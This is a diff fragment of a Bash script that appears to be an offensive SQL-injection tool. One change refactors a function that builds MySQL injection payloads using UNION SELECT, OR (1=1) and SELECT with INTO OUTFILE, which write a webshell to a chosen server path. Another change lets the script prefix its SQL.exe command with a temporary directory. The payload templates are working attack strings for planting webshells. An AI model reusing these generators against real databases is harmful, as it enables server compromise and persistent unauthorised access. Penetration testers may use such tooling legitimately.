@@ -166,13 +166,13 @@ get_mysql_injection() {
         webshell_injection="'$webshell'"
     fi
     if [[ ! -z "$sqli_type" ]] && [[ $sqli_type == "union"  ]]; then
-        echo  " UNION SELECT $front_null_values $webshell_injection $back_null_values INTO OUTFILE '$outfile_location' FIELDS ESCAPED BY ''; -- //"
-              
+        output_cmd=" UNION SELECT $front_null_values $webshell_injection $back_null_values INTO OUTFILE '$outfile_location' FIELDS ESCAPED BY ''; -- //"    
     elif [[ ! -z "$sqli_type" ]] && [[ $sqli_type == "or"  ]]; then
-        echo  " OR (1=1) IN SELECT $webshell_injection INTO OUTFILE '$outfile_location' FIELDS ESCAPED BY ''; -- //"
+        output_cmd=" OR (1=1) IN SELECT $webshell_injection INTO OUTFILE '$outfile_location' FIELDS ESCAPED BY ''; -- //"
     else
-        echo  " SELECT $webshell_injection INTO OUTFILE '$outfile_location' FIELDS ESCAPED BY ''; -- //"
+        output_cmd=" SELECT $webshell_injection INTO OUTFILE '$outfile_location' FIELDS ESCAPED BY ''; -- //"
     fi
+    echo "$output_cmd"
 }
 
 get_mssql_injection_cmd_default() {
@@ -684,7 +684,11 @@ get_sql_exe_command() {
     sql_cmd=$(minimize_script "$sql_cmd")
     sql_cmd=$(escape_double_quotes "$sql_cmd")
     sql_cmd=$(trim "$sql_cmd")
-    echo ".\SQL.exe $server $database --% \"$sql_cmd\""
+    local path="."
+    if [[ ! -z "$temp_dir" ]]; then
+        path="$temp_dir"
+    fi
+    echo "$path\SQL.exe $server $database --% \"$sql_cmd\""
 }
 
 get_sql_command_open_query() {
